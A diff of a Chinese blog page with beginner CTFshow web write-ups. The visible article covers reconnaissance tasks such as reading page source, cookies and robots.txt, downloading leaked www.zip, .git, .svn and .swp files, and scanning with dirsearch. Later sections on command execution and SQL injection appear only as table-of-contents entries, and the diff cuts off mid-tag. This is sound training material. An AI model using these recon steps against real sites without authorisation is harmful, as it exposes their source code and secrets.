@@ -1,4 +1,4 @@
-<!doctype html><html lang=zh-cn dir=ltr><head><meta charset=utf-8><meta name=viewport content='width=device-width,initial-scale=1'><meta name=description content="信息搜集 web1 右键打开网页源代码\nweb2 右键打不开，使用快捷键ctrl+ U\nweb3 F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag\n在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解\n"><title>CTFshow-web入门</title><link rel=canonical href=https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/><link rel=stylesheet href=/scss/style.min.833d6eed45de56f48306bf57268d5b8cdfc8a60e8e7bdc99810464fcd033f7c6.css><meta property='og:title' content="CTFshow-web入门"><meta property='og:description' content="信息搜集 web1 右键打开网页源代码\nweb2 右键打不开，使用快捷键ctrl+ U\nweb3 F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag\n在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解\n"><meta property='og:url' content='https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/'><meta property='og:site_name' content='mawei'><meta property='og:type' content='article'><meta property='article:section' content='Post'><meta property='article:published_time' content='2026-11-26T00:00:00+00:00'><meta property='article:modified_time' content='2026-11-26T00:00:00+00:00'><meta name=twitter:title content="CTFshow-web入门"><meta name=twitter:description content="信息搜集 web1 右键打开网页源代码\nweb2 右键打不开，使用快捷键ctrl+ U\nweb3 F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag\n在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解\n"><link rel="shortcut icon" href=/favicon.ico></head><body class=article-page><script>(function(){const e="StackColorScheme";localStorage.getItem(e)||localStorage.setItem(e,"auto")})()</script><script>(function(){const t="StackColorScheme",e=localStorage.getItem(t),n=window.matchMedia("(prefers-color-scheme: dark)").matches===!0;e=="dark"||e==="auto"&&n?document.documentElement.dataset.scheme="dark":document.documentElement.dataset.scheme="light"})()</script><div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky"><button class="hamburger hamburger--spin" type=button id=toggle-menu aria-label=切换菜单>
+<!doctype html><html lang=zh-cn dir=ltr><head><meta charset=utf-8><meta name=viewport content='width=device-width,initial-scale=1'><meta name=description content="信息搜集 web1 右键打开网页源代码\nweb2 右键打不开，使用快捷键ctrl+ U\nweb3 F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag\n在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解\n"><title>CTFshow-web入门</title><link rel=canonical href=https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/><link rel=stylesheet href=/scss/style.min.833d6eed45de56f48306bf57268d5b8cdfc8a60e8e7bdc99810464fcd033f7c6.css><meta property='og:title' content="CTFshow-web入门"><meta property='og:description' content="信息搜集 web1 右键打开网页源代码\nweb2 右键打不开，使用快捷键ctrl+ U\nweb3 F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag\n在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解\n"><meta property='og:url' content='https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/'><meta property='og:site_name' content='mawei'><meta property='og:type' content='article'><meta property='article:section' content='Post'><meta property='article:published_time' content='2026-12-15T00:00:00+00:00'><meta property='article:modified_time' content='2026-12-15T00:00:00+00:00'><meta name=twitter:title content="CTFshow-web入门"><meta name=twitter:description content="信息搜集 web1 右键打开网页源代码\nweb2 右键打不开，使用快捷键ctrl+ U\nweb3 F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag\n在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解\n"><link rel="shortcut icon" href=/favicon.ico></head><body class=article-page><script>(function(){const e="StackColorScheme";localStorage.getItem(e)||localStorage.setItem(e,"auto")})()</script><script>(function(){const t="StackColorScheme",e=localStorage.getItem(t),n=window.matchMedia("(prefers-color-scheme: dark)").matches===!0;e=="dark"||e==="auto"&&n?document.documentElement.dataset.scheme="dark":document.documentElement.dataset.scheme="light"})()</script><div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky"><button class="hamburger hamburger--spin" type=button id=toggle-menu aria-label=切换菜单>
 <span class=hamburger-box><span class=hamburger-inner></span></span></button><header><figure class=site-avatar><a href=/><img src=/img/avatar_hu_6faad56a2de73f11.png width=300 height=300 class=site-logo loading=lazy alt=Avatar>
 </a><span class=emoji>🍥</span></figure><div class=site-meta><h1 class=site-name><a href=/>mawei</a></h1><h2 class=site-description>轻者无敌，快者不破。</h2></div></header><ol class=menu-social><li><a href=https://space.bilibili.com/446969727 target=_blank title=Bilibili rel=me><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon icon-tabler icons-tabler-outline icon-tabler-brand-bilibili"><path stroke="none" d="M0 0h24v24H0z" fill="none"/><path d="M3 10a4 4 0 014-4h10a4 4 0 014 4v6a4 4 0 01-4 4H7a4 4 0 01-4-4v-6"/><path d="M8 3l2 3"/><path d="M16 3l-2 3"/><path d="M9 13v-2"/><path d="M15 11v2"/></svg></a></li><li><a href=https://github.com/mw-spec target=_blank title=GitHub rel=me><svg class="icon icon-tabler icon-tabler-brand-github" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z" fill="none"/><path d="M9 19c-4.3 1.4-4.3-2.5-6-3m12 5v-3.5c0-1 .1-1.4-.5-2 2.8-.3 5.5-1.4 5.5-6a4.6 4.6.0 00-1.3-3.2 4.2 4.2.0 00-.1-3.2s-1.1-.3-3.5 1.3a12.3 12.3.0 00-6.2.0C6.5 2.8 5.4 3.1 5.4 3.1a4.2 4.2.0 00-.1 3.2A4.6 4.6.0 004 9.5c0 4.6 2.7 5.7 5.5 6-.6.6-.6 1.2-.5 2V21"/></svg></a></li></ol><ol class=menu id=main-menu><li><a href=/><svg class="icon icon-tabler icon-tabler-home" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><polyline points="5 12 3 12 12 3 21 12 19 12"/><path d="M5 12v7a2 2 0 002 2h10a2 2 0 002-2v-7"/><path d="M9 21v-6a2 2 0 012-2h2a2 2 0 012 2v6"/></svg>
 <span>主页</span></a></li><li><a href=/%E5%85%B3%E4%BA%8E/><svg class="icon icon-tabler icon-tabler-user" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><circle cx="12" cy="7" r="4"/><path d="M6 21v-2a4 4 0 014-4h4a4 4 0 014 4v2"/></svg>
@@ -7,8 +7,8 @@
 <span>搜索</span></a></li><li><a href=/%E5%8F%8B%E9%93%BE/><svg class="icon icon-tabler icon-tabler-link" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><path d="M10 14a3.5 3.5.0 005 0l4-4a3.5 3.5.0 00-5-5l-.5.5"/><path d="M14 10a3.5 3.5.0 00-5 0l-4 4a3.5 3.5.0 005 5l.5-.5"/></svg>
 <span>友链</span></a></li><li class=menu-bottom-section><ol class=menu><li id=dark-mode-toggle><svg class="icon icon-tabler icon-tabler-toggle-left" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><circle cx="8" cy="12" r="2"/><rect x="2" y="6" width="20" height="12" rx="6"/></svg>
 <svg class="icon icon-tabler icon-tabler-toggle-right" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><circle cx="16" cy="12" r="2"/><rect x="2" y="6" width="20" height="12" rx="6"/></svg>
-<span>暗色模式</span></li></ol></li></ol></aside><aside class="sidebar right-sidebar sticky"><section class="widget archives"><div class=widget-icon><svg class="icon icon-tabler icon-tabler-hash" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><line x1="5" y1="9" x2="19" y2="9"/><line x1="5" y1="15" x2="19" y2="15"/><line x1="11" y1="4" x2="7" y2="20"/><line x1="17" y1="4" x2="13" y2="20"/></svg></div><h2 class="widget-title section-title">目录</h2><div class=widget--toc><nav id=TableOfContents><ol><li><a href=#信息搜集>信息搜集</a><ol><li><a href=#web1>web1</a></li><li><a href=#web2>web2</a></li><li><a href=#web3>web3</a></li><li><a href=#web4>web4</a></li><li><a href=#web5>web5</a></li><li><a href=#web6>web6</a></li><li><a href=#web7>web7</a></li><li><a href=#web8>web8</a></li><li><a href=#web9>web9</a></li><li><a href=#web10>web10</a></li><li><a href=#web11>web11</a></li><li><a href=#web12>web12</a></li><li><a href=#web13>web13</a></li><li><a href=#web14>web14</a></li><li><a href=#web15>web15</a></li><li><a href=#web16>web16</a></li><li><a href=#web17>web17</a><ol><li><a href=#dirsearch参数速查>dirsearch参数速查</a></li></ol></li><li><a href=#web18>web18</a></li><li><a href=#web19>web19</a></li><li><a href=#web20>web20</a></li><li><a href=#知识点汇总>知识点汇总</a><ol><li><a href=#1-基础源代码与客户端行为-web-1-3-10-18-19>1. 基础源代码与客户端行为 (Web 1-3, 10, 18-19)</a></li><li><a href=#2-敏感文件与配置泄露-web-4-9-17-20>2. 敏感文件与配置泄露 (Web 4-9, 17, 20)</a></li><li><a href=#3-版本控制系统泄露-web-7-8>3. 版本控制系统泄露 (Web 7-8)</a></li><li><a href=#4-域名与服务侦察-web-11-16>4. 域名与服务侦察 (Web 11, 16)</a></li><li><a href=#5-后台管理与逻辑缺陷-web-12-15>5. 后台管理与逻辑缺陷 (Web 12-15)</a></li></ol></li></ol></li><li><a href=#爆破>爆破</a><ol><li><a href=#web21>web21</a></li><li><a href=#web22>web22</a></li><li><a href=#web23>web23</a></li><li><a href=#web24>web24</a></li><li><a href=#web25>web25</a></li><li><a href=#web26>web26</a></li><li><a href=#web27>web27</a></li><li><a href=#web28>web28</a></li><li><a href=#知识点汇总-1>知识点汇总</a><ol><li><a href=#1-http-认证与-base64-爆破-web-21>1. HTTP 认证与 Base64 爆破 (Web 21)</a></li><li><a href=#2-php-伪随机数漏洞-web-23-24-25>2. PHP 伪随机数漏洞 (Web 23, 24, 25)</a></li><li><a href=#3-复杂爆破模式-web-27-28>3. 复杂爆破模式 (Web 27, 28)</a></li><li><a href=#4-逻辑绕过与安装包残留-web-26>4. 逻辑绕过与安装包残留 (Web 26)</a></li></ol></li></ol></li><li><a href=#命令执行>命令执行</a><ol><li><a href=#web29>web29</a></li><li><a href=#web30>web30</a><ol><li><a href=#第一步查看目录文件>第一步：查看目录文件</a></li><li><a href=#第二步读取文件内容>第二步：读取文件内容</a></li></ol></li><li><a href=#web31>web31</a><ol><li><a href=#绕过思路>绕过思路</a></li><li><a href=#构造-payload>构造 Payload</a></li></ol></li><li><a href=#web32>web32</a><ol><li><a href=#绕过思路-1>绕过思路</a></li><li><a href=#payload>Payload</a></li></ol></li><li><a href=#web33>web33</a><ol><li><a href=#1-核心过滤分析>1. 核心过滤分析</a></li><li><a href=#2-绕过思路文件包含-include>2. 绕过思路：文件包含 (Include)</a></li><li><a href=#payload-构造>Payload 构造：</a></li></ol></li><li><a href=#web34>web34</a><ol><li><a href=#payload-1>Payload</a></li></ol></li><li><a href=#web35>Web35</a><ol><li><a href=#代码逻辑分析>代码逻辑分析</a></li><li><a href=#payload-2>Payload</a></li></ol></li><li><a href=#web36>web36</a><ol><li><a href=#最终-payload-构造>最终 Payload 构造</a></li></ol></li><li><a href=#web37>web37</a><ol><li><a href=#核心代码审计>核心代码审计</a></li><li><a href=#payload-3>payload</a></li><li><a href=#data-协议><code>data:</code> 协议</a></li></ol></li><li><a href=#web38>web38</a><ol><li><a href=#代码逻辑分析-1>代码逻辑分析</a></li></ol></li><li><a href=#web39>web39</a></li><li><a href=#web40>web40</a><ol><li><a href=#第一步确认环境与注入点>第一步：确认环境与注入点</a></li><li><a href=#第二步测试并寻找当前目录>第二步：测试并寻找“当前目录”</a></li><li><a href=#第三步查看文件列表>第三步：查看文件列表</a></li><li><a href=#第四步移动指针定位文件>第四步：移动指针定位文件</a></li><li><a href=#第五步读取文件源码最终-payload>第五步：读取文件源码（最终 Payload）</a></li></ol></li></ol></li><li><a href=#文件包含>文件包含</a><ol><li><a href=#web78>web78</a><ol><li><a href=#phpfilter-知识点><code>php://filter</code> 知识点</a></li></ol></li></ol></li><li><a href=#sql注入>sql注入</a><ol><li><a href=#web171>web171</a></li></ol></li></ol></nav></div></section></aside><main class="main full-width"><article class=main-article><header class=article-header><div class=article-details><header class=article-category><a href=/categories/web/>Web</a></header><div class=article-title-wrapper><h2 class=article-title><a href=/p/ctfshow-web%E5%85%A5%E9%97%A8/>CTFshow-web入门</a></h2></div><footer class=article-time><div><svg class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><path d="M11.795 21H5a2 2 0 01-2-2V7a2 2 0 012-2h12a2 2 0 012 2v4"/><circle cx="18" cy="18" r="4"/><path d="M15 3v4"/><path d="M7 3v4"/><path d="M3 11h16"/><path d="M18 16.496V18l1 1"/></svg>
-<time class=article-time--published datetime=2026-11-26T00:00:00Z>2026-11-26</time></div></footer></div></header><section class=article-content><h2 id=信息搜集>信息搜集</h2><h3 id=web1>web1</h3><p>右键打开网页源代码</p><h3 id=web2>web2</h3><p>右键打不开，使用快捷键<code>ctrl+ U</code></p><h3 id=web3>web3</h3><p>F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag</p><p>在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解</p><h3 id=web4>web4</h3><p>题目提示robos.txt可能泄露信息，尝试访问url/robots.txt,响应结果出现flagishere.txt文件，又尝试访问url/flagishere.txt，拿到flag</p><p>robots.txt 是放在网站根目录下的一个纯文本文件，相当于一个用来告诉搜索引擎爬虫“哪些地方可以爬，哪些地方不要爬” 的说明书。这道入门题目中 ，提示了robots.txt的信息，进而可以在题目url中添加robots.txt的后缀，获取到/flagishere.txt的关键信息，继续访问/flagishere.txt的内容，获取到flag</p><h3 id=web5>web5</h3><p>根据题目提示：phps源码泄露有时候能帮上忙，在地址栏输入/index.phps，下载文件，打开后发现flag</p><p>phps泄露一般指的是服务器把 &ldquo;.phps&rdquo; 结尾的 PHP 源码文件直接当“高亮源码”给你看了，导致代码泄露，在ctf中，主要包括两种方式第一种比较基础，为直接修改后缀，添加index.phps的后缀可以直接下载php源码，进而直接获取flag等直接信息；第二种稍为进阶，利用/ robots.txt / 备份目录。这道题目提示为phps源码泄露，直接利用第一种方式，添加后缀直接下载源码，获取到flag信息</p><h3 id=web6>web6</h3><p>在url后加www.zip，然后得到文本文档，这个题需要注意的是点开文本文档是拿不到flag，需要把文件名复制到url后面回车得到</p><p>dirsearch脚本的初步使用与解压源码 dirsearch:一个用字典暴力枚举 Web 目录 / 文件的 Python 脚本;www.zip:把整站源码打包备份成 <a class=link href=http://www.zip/ target=_blank rel=noopener>www.zip</a> 放在网站根目录，却没做好访问控制，结果你可以直接通过 URL 把它下回来。先扫描，后访问，得到对应的flag信息。</p><h3 id=web7>web7</h3><p>直接访问url/.git/index.php</p><p>版本控制与git仓库的初步理解 Git 是一个分布式的版本控制系统，广泛应用于代码管理。它允许开发者追踪项目文件的更改历史，并协作开发。 Git 泄露 、版本控制漏洞是常见的安全问题，在开发者没有适当配置 Git 的情况下，直接利用dirsearch进行扫描，得到对应的git文件与ok状态的访问地址；之后直接进行访问，得到对应的flag</p><h3 id=web8>web8</h3><p>直接访问url/.svn/</p><p>版本控制与svn仓库的初步理解 在 CTF Web 题中， SVN（Subversion）和版本控制系统经常作为 漏洞和信息泄露的来源 ，类似于 Git，但其工作方式和使用场景有所不同。通过对 SVN 版本控制系统的配置不当或目录泄露，攻击者可以访问到项目的源代码、历史记录、敏感信息甚至是 flag。 svn泄露 、版本控制漏洞是常见的安全问题，在开发人员和系统管理员忽略配置 svn的情况下，直接利用dirsearch进行扫描，得到对应的.svn文件与ok状态的访问地址；之后直接进行访问，得到对应的flag</p><h3 id=web9>web9</h3><p>直接访问url/index.php.swp</p><p>vim缓存信息泄露的初步理解 “vim 缓存信息泄露”，本质就是出题人 / 开发在服务器上用 vim 编辑源码 ，留下了各种 编辑器缓存 / 备份文件 （<code>.swp</code>、<code>~</code>、<code>.bak</code> 等），结果这些文件也被 Web 服务器当成普通文件对外开放了，导致 <strong>源代码泄露</strong> 。 根据提示信息，采取手动猜路径的方法，直接得到.swp文件，得到flag。</p><h3 id=web10>web10</h3><p>F12,cookie中包含flag，url解码</p><p>cookie的初步理解 在ctf中， cooki相当于“服务器放在你浏览器里的小纸条，你用它上交‘身份’，而我们要想法看懂、改掉甚至伪造这张纸条。 根据题目中对于cookie的提示，先采用最简单的抓包方式，直接利用f12开发者工具进行抓包，获取到对应的信息如下，从中可以明显看到cookie中包含flag信息</p><h3 id=web11>web11</h3><p>通过dns检查查询flag <a class=link href=https://zijian.aliyun.com/ target=_blank rel=noopener>https://zijian.aliyun.com/</a> TXT 记录，一般指为某个主机名或域名设置的说明。</p><p>查找flag.ctfshow.com域名下的txt记录</p><p>由于动态更新，txt记录会变，最终flag flag{just_seesee}</p><h3 id=web12>web12</h3><p>查看robots.txt文件</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+<span>暗色模式</span></li></ol></li></ol></aside><aside class="sidebar right-sidebar sticky"><section class="widget archives"><div class=widget-icon><svg class="icon icon-tabler icon-tabler-hash" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><line x1="5" y1="9" x2="19" y2="9"/><line x1="5" y1="15" x2="19" y2="15"/><line x1="11" y1="4" x2="7" y2="20"/><line x1="17" y1="4" x2="13" y2="20"/></svg></div><h2 class="widget-title section-title">目录</h2><div class=widget--toc><nav id=TableOfContents><ol><li><a href=#信息搜集>信息搜集</a><ol><li><a href=#web1>web1</a></li><li><a href=#web2>web2</a></li><li><a href=#web3>web3</a></li><li><a href=#web4>web4</a></li><li><a href=#web5>web5</a></li><li><a href=#web6>web6</a></li><li><a href=#web7>web7</a></li><li><a href=#web8>web8</a></li><li><a href=#web9>web9</a></li><li><a href=#web10>web10</a></li><li><a href=#web11>web11</a></li><li><a href=#web12>web12</a></li><li><a href=#web13>web13</a></li><li><a href=#web14>web14</a></li><li><a href=#web15>web15</a></li><li><a href=#web16>web16</a></li><li><a href=#web17>web17</a><ol><li><a href=#dirsearch参数速查>dirsearch参数速查</a></li></ol></li><li><a href=#web18>web18</a></li><li><a href=#web19>web19</a></li><li><a href=#web20>web20</a></li><li><a href=#知识点汇总>知识点汇总</a><ol><li><a href=#1-基础源代码与客户端行为-web-1-3-10-18-19>1. 基础源代码与客户端行为 (Web 1-3, 10, 18-19)</a></li><li><a href=#2-敏感文件与配置泄露-web-4-9-17-20>2. 敏感文件与配置泄露 (Web 4-9, 17, 20)</a></li><li><a href=#3-版本控制系统泄露-web-7-8>3. 版本控制系统泄露 (Web 7-8)</a></li><li><a href=#4-域名与服务侦察-web-11-16>4. 域名与服务侦察 (Web 11, 16)</a></li><li><a href=#5-后台管理与逻辑缺陷-web-12-15>5. 后台管理与逻辑缺陷 (Web 12-15)</a></li></ol></li></ol></li><li><a href=#爆破>爆破</a><ol><li><a href=#web21>web21</a></li><li><a href=#web22>web22</a></li><li><a href=#web23>web23</a></li><li><a href=#web24>web24</a></li><li><a href=#web25>web25</a></li><li><a href=#web26>web26</a></li><li><a href=#web27>web27</a></li><li><a href=#web28>web28</a></li><li><a href=#知识点汇总-1>知识点汇总</a><ol><li><a href=#1-http-认证与-base64-爆破-web-21>1. HTTP 认证与 Base64 爆破 (Web 21)</a></li><li><a href=#2-php-伪随机数漏洞-web-23-24-25>2. PHP 伪随机数漏洞 (Web 23, 24, 25)</a></li><li><a href=#3-复杂爆破模式-web-27-28>3. 复杂爆破模式 (Web 27, 28)</a></li><li><a href=#4-逻辑绕过与安装包残留-web-26>4. 逻辑绕过与安装包残留 (Web 26)</a></li></ol></li></ol></li><li><a href=#命令执行>命令执行</a><ol><li><a href=#web29>web29</a></li><li><a href=#web30>web30</a><ol><li><a href=#第一步查看目录文件>第一步：查看目录文件</a></li><li><a href=#第二步读取文件内容>第二步：读取文件内容</a></li></ol></li><li><a href=#web31>web31</a><ol><li><a href=#绕过思路>绕过思路</a></li><li><a href=#构造-payload>构造 Payload</a></li></ol></li><li><a href=#web32>web32</a><ol><li><a href=#绕过思路-1>绕过思路</a></li><li><a href=#payload>Payload</a></li></ol></li><li><a href=#web33>web33</a><ol><li><a href=#1-核心过滤分析>1. 核心过滤分析</a></li><li><a href=#2-绕过思路文件包含-include>2. 绕过思路：文件包含 (Include)</a></li><li><a href=#payload-构造>Payload 构造：</a></li></ol></li><li><a href=#web34>web34</a><ol><li><a href=#payload-1>Payload</a></li></ol></li><li><a href=#web35>Web35</a><ol><li><a href=#代码逻辑分析>代码逻辑分析</a></li><li><a href=#payload-2>Payload</a></li></ol></li><li><a href=#web36>web36</a><ol><li><a href=#最终-payload-构造>最终 Payload 构造</a></li></ol></li><li><a href=#web37>web37</a><ol><li><a href=#核心代码审计>核心代码审计</a></li><li><a href=#payload-3>payload</a></li><li><a href=#data-协议><code>data:</code> 协议</a></li></ol></li><li><a href=#web38>web38</a><ol><li><a href=#代码逻辑分析-1>代码逻辑分析</a></li></ol></li><li><a href=#web39>web39</a></li><li><a href=#web40>web40</a><ol><li><a href=#第一步确认环境与注入点>第一步：确认环境与注入点</a></li><li><a href=#第二步测试并寻找当前目录>第二步：测试并寻找“当前目录”</a></li><li><a href=#第三步查看文件列表>第三步：查看文件列表</a></li><li><a href=#第四步移动指针定位文件>第四步：移动指针定位文件</a></li><li><a href=#第五步读取文件源码最终-payload>第五步：读取文件源码（最终 Payload）</a></li></ol></li><li><a href=#web41>web41</a></li><li><a href=#web42>web42</a></li><li><a href=#web43>web43</a></li><li><a href=#web44>web44</a></li><li><a href=#web45>web45</a></li><li><a href=#web46>web46</a></li><li><a href=#web47>web47</a></li><li><a href=#web48>web48</a></li><li><a href=#web49>web49</a></li><li><a href=#web50>web50</a></li><li><a href=#web51>web51</a></li><li><a href=#web52>web52</a></li><li><a href=#web53>web53</a></li><li><a href=#web54>web54</a></li><li><a href=#web55>web55</a></li></ol></li><li><a href=#文件包含>文件包含</a><ol><li><a href=#web78>web78</a><ol><li><a href=#phpfilter-知识点><code>php://filter</code> 知识点</a></li></ol></li></ol></li><li><a href=#sql注入>sql注入</a><ol><li><a href=#web171>web171</a></li></ol></li></ol></nav></div></section></aside><main class="main full-width"><article class=main-article><header class=article-header><div class=article-details><header class=article-category><a href=/categories/web/>Web</a></header><div class=article-title-wrapper><h2 class=article-title><a href=/p/ctfshow-web%E5%85%A5%E9%97%A8/>CTFshow-web入门</a></h2></div><footer class=article-time><div><svg class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" 